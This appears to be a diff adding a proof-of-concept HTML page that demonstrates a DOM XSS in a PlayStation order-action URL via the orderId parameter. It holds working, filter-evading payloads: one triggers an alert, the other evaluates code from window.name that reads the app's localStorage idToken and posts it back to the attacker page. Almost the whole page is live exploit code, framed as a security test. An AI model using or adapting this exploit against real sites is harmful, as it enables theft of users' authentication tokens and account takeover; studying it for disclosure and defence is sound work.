@@ -1,0 +1,14 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>order-action XSS test</title>
+<h3>Demonstrates a DOM XSS in https://codes.playstation.net/order-action (orderId)</h3>
+<p>Security test, made-up id q7zk. Link 1 shows alert(document.domain). Button 2 runs code passed in window.name, which sends the app's localStorage idToken back to this page. Use it only with a dummy token in a test browser. Nothing is sent to a server.</p>
+<p><a id=a>1. Open the order</a></p><p><button id=b>2. Open the order (code from window.name)</button></p><pre id=o></pre>
+<script>
+const S='{{lngs}}',B='https://codes.playstation.net/order-action?id=q7zk&eventType=q7zk&orderId=';
+const P1=`<b tabindex=1 auto${S}focus onfo${S}cus=al${S}ert(docu${S}ment.domain)>q7</b>`;
+const P2=`<b tabindex=1 auto${S}focus onfo${S}cus=ev${S}al(name)>q7</b>`;
+a.href=B+encodeURIComponent(P1);
+const code="if(!window.q7){window.q7=1;opener.postMessage({origin:location.origin,idToken:localStorage.getItem('idToken'),language:localStorage.getItem('i18nextLng')},'*')}";
+b.onclick=()=>open(B+encodeURIComponent(P2),code);
+addEventListener('message',e=>{o.textContent+='message from '+e.origin+': '+JSON.stringify(e.data)+'\n'});
+</script>
